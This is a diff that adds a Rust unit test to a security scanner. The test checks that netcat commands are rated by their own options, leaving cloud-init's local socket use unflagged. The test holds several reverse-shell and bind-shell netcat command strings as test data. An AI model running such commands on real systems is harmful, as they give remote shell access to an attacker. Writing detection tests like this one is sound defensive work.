@@ -8,6 +8,7 @@ use scanner::config::Config;
 use scanner::finding::Finding;
 use scanner::modules::desktop_session::desktops::xfconf_properties;
 use scanner::modules::desktop_session::files::thunar_commands;
+use scanner::modules::common::analyze_command;
 use scanner::modules::filemarks::judge_capabilities;
 use scanner::modules::{Collector, ScanCtx};
 use scanner::report::Report;
@@ -386,4 +387,15 @@ fn names_and_rights_that_debians_own_programs_have_are_no_news() {
     assert_eq!(judge(), 1);
     write(root, "/usr/bin/slock", "replaced");
     assert_eq!(judge(), 2);
+}
+
+#[test]
+fn netcat_is_judged_by_its_own_options() {
+    let cfg = Config::default();
+    let critical = |command: &str| analyze_command(command, &cfg).iter().any(|issue| issue.severity == Severity::Critical);
+    // cloud-init's units, as Debian ships them: the -c is the shell's
+    assert!(!critical("sh -c 'echo \"start\" | nc -Uu -W1 /run/cloud-init/share/config.sock -s /run/cloud-init/share/config-return.sock | sh'"));
+    for command in ["nc -e /bin/sh 203.0.113.9 4444", "sh -c 'nc 203.0.113.9 4444 -e /bin/sh'", "/usr/bin/ncat --sh-exec bash 203.0.113.9 4444", "nc -lvpe /bin/sh 4444", "nc.traditional -c bash 203.0.113.9 4444"] {
+        assert!(critical(command), "{command}");
+    }
 }
